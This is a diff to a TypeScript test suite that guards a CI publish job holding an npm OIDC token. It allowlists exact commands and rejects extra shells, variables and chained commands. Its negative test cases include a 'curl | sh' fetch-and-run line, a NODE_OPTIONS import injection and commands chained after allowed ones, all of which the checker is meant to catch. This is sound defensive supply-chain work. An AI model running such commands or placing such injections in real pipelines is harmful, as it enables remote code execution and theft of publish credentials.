@@ -58,26 +58,62 @@ function installsDependencies(run: string): boolean {
   );
 }
 
-/** The only npm commands a job holding the token may run: npm installing itself, and the publish of a tarball. */
-const TOKEN_NPM = [
+/**
+ * Every command a job holding the token may run, whole: npm installing itself
+ * with `--ignore-scripts`, the toolchain check, and the publish step's script.
+ * Anything else that runs there can ask for the token and publish with
+ * provenance, so a command passes only by matching one of these from start to
+ * end, never by naming no package manager: a check of the package managers
+ * alone let a run of `build.ts`, `curl | sh` and a local binary through (#393,
+ * second review).
+ */
+const TOKEN_COMMANDS = [
   /^npm install --global --ignore-scripts npm@\d+\.\d+\.\d+$/,
-  /^npm publish "\.\/politburo-cli-\$\{TAG#cli-v\}\.tgz" .* --ignore-scripts$/,
+  /^node packages\/cli\/tools\/build\/release-toolchain\.ts$/,
+  /^case "\$\{TAG#cli-v\}" in$/,
+  /^\*-\*\) dist_tag=next ;;$/,
+  /^\*\) dist_tag=latest ;;$/,
+  /^esac$/,
+  /^npm publish "\.\/politburo-cli-\$\{TAG#cli-v\}\.tgz" --provenance --access public --tag "\$dist_tag" --ignore-scripts$/,
 ] as const;
 /** The only actions a job holding the token may use, none of which installs a package. */
 const TOKEN_ACTIONS = ["actions/checkout@", "actions/setup-node@", "actions/download-artifact@"] as const;
+/** The only variable a step there may set: `NODE_OPTIONS` or an `npm_config_` one would change what runs. */
+const TOKEN_ENV = { TAG: `$\{{ github.ref_name }}` } as const;
 
-/** What a job holding the token runs beyond what it may: commands and actions. */
+/**
+ * What steps in a job holding the token run beyond what they may: an action,
+ * a command, a shell of their own, which could read the allowed lines as
+ * another language, or a variable.
+ */
 function beyondTokenRules(stepsOfJob: readonly unknown[]): readonly string[] {
   return stepsOfJob.flatMap((step) => {
     const uses = at(step, "uses");
     if (typeof uses === "string") return TOKEN_ACTIONS.some((allowed) => uses.startsWith(allowed)) ? [] : [uses];
     const run = at(step, "run");
-    if (typeof run !== "string") return [];
-    return commands(run).filter(
-      (line) =>
-        installsDependencies(line) || (/\bnpm\b/.test(line) && !TOKEN_NPM.some((allowed) => allowed.test(line))),
+    const shell = at(step, "shell");
+    const env = Object.entries(Object(at(step, "env"))).flatMap(([name, value]) =>
+      Object.hasOwn(TOKEN_ENV, name) && Reflect.get(TOKEN_ENV, name) === value ? [] : [`env ${name}`],
     );
+    return [
+      ...(shell === undefined ? [] : [`shell ${String(shell)}`]),
+      ...env,
+      ...(typeof run === "string"
+        ? commands(run).filter((line) => !TOKEN_COMMANDS.some((allowed) => allowed.test(line)))
+        : []),
+    ];
   });
+}
+
+/** What a job holding the token is given beyond its steps that changes what they run: variables and defaults. */
+function beyondTokenJob(job: string): readonly string[] {
+  return [
+    ...(["env", "defaults"] as const).flatMap((key) => (at(WORKFLOW, key) === undefined ? [] : [`workflow ${key}`])),
+    ...(["env", "defaults", "container", "services"] as const).flatMap((key) =>
+      at(WORKFLOW, "jobs", job, key) === undefined ? [] : [`${key}`],
+    ),
+    ...beyondTokenRules(steps(job)),
+  ];
 }
 
 const holdsToken = (job: string): boolean => at(WORKFLOW, "jobs", job, "permissions", "id-token") === "write";
@@ -100,7 +136,7 @@ it("builds in one job and publishes from another, in the environment npm, the on
 it("gives the OIDC token to no job that installs dependencies or runs a package's scripts", () => {
   const jobs = Object.keys(Object(at(WORKFLOW, "jobs")));
   const offenders = jobs.flatMap((job) =>
-    holdsToken(job) ? beyondTokenRules(steps(job)).map((what) => `${job}: ${what}`) : [],
+    holdsToken(job) ? beyondTokenJob(job).map((what) => `${job}: ${what}`) : [],
   );
   expect(offenders).toEqual([]);
   // Every job with a token is one this file reads, so none escapes the check above.
@@ -133,9 +169,20 @@ it("gives the OIDC token to no job that installs dependencies or runs a package'
     { run: "npm pack" },
     { run: "npm publish --provenance" },
     { uses: "pnpm/action-setup@73e46992e05b19abd31f2f3c20e0e7370d762115" },
+    // The second review's three, each of which named no package manager.
+    { run: "node packages/host-cloudflare/tools/build/build.ts --version 1.0.0 --out x" },
+    { run: "curl -s https://example.invalid/x | sh" },
+    { run: "./node_modules/.bin/esbuild --version" },
+    // An allowed command with more after it, a shell that reads it as another language, and a variable.
+    { run: "node packages/cli/tools/build/release-toolchain.ts && node x.ts" },
+    { run: "esac; node x.ts" },
+    { run: "node packages/cli/tools/build/release-toolchain.ts", shell: "python {0}" },
+    { run: "node packages/cli/tools/build/release-toolchain.ts", env: { NODE_OPTIONS: "--import=./x.mjs" } },
+    { run: "npm install --global --ignore-scripts npm@11.21.3", env: { TAG: "host-v1" } },
   ])
     expect(beyondTokenRules([step])).not.toEqual([]);
   expect(beyondTokenRules(steps("publish"))).toEqual([]);
+  expect(beyondTokenJob("publish")).toEqual([]);
 });
 
 it("runs each tag in a concurrency group of its own, never cut short, so a waiting tag is never dropped", () => {
